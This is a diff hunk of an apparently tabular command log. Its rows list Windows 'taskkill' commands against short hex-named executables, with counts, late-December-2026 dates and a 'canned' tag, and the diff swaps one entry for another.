@@ -12313,7 +12338,6 @@ taskkill /f /im wd2856.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd37d6.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd5289.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd613e.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
-taskkill /f /im wd73b0.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im wd7b2e.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd940d.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wdaf0d.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
@@ -12326,6 +12350,7 @@ taskkill /f /im wf351f.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wf4f88.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im wf5cfa.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wf6e26.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
+taskkill /f /im wfa06e.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im wfae52.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wfe0a8.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /pid 11668,other,1,1,2026-12-28,2026-12-28,canned
